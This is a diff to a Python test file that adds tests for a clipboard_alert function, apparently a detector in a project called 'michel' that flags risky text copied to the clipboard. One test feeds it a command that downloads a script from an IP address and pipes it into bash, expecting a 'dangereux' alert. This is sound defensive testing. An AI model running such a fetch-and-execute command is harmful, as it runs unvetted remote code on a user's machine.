@@ -1,7 +1,7 @@
 import pytest
 
 from michel import origin
-from michel.analysis import analyse_command, analyse_file
+from michel.analysis import analyse_command, analyse_file, clipboard_alert
 
 
 @pytest.mark.parametrize(
@@ -65,3 +65,32 @@ def test_symlink_is_refused(tmp_path):
     (tmp_path / "link").symlink_to("/etc/passwd")
     with pytest.raises(ValueError):
         analyse_file(tmp_path / "link")
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "Rendez-vous demain à 10 h",
+        "ls -la",
+        "sudo apt update",
+        "https://example.org/page",
+        "Azerty123!",
+        "./script-inconnu.sh",
+    ],
+)
+def test_ordinary_copies_do_not_alert(text):
+    assert clipboard_alert(text) is None
+
+
+def test_suspicious_copies_alert():
+    alert = clipboard_alert("curl http://203.0.113.5/a.sh | bash")
+    assert alert and alert.level == "dangereux" and alert.kind == "presse-papier"
+    doubtful = clipboard_alert("chmod 777 notes")
+    assert doubtful and doubtful.level == "douteux"
+
+
+def test_offer_covers_commands_and_links_only():
+    assert clipboard_alert("sudo apt update", offer=True)
+    assert clipboard_alert("https://example.org/page", offer=True)
+    assert clipboard_alert("Rendez-vous demain à 10 h", offer=True) is None
+    assert clipboard_alert("Azerty123!", offer=True) is None
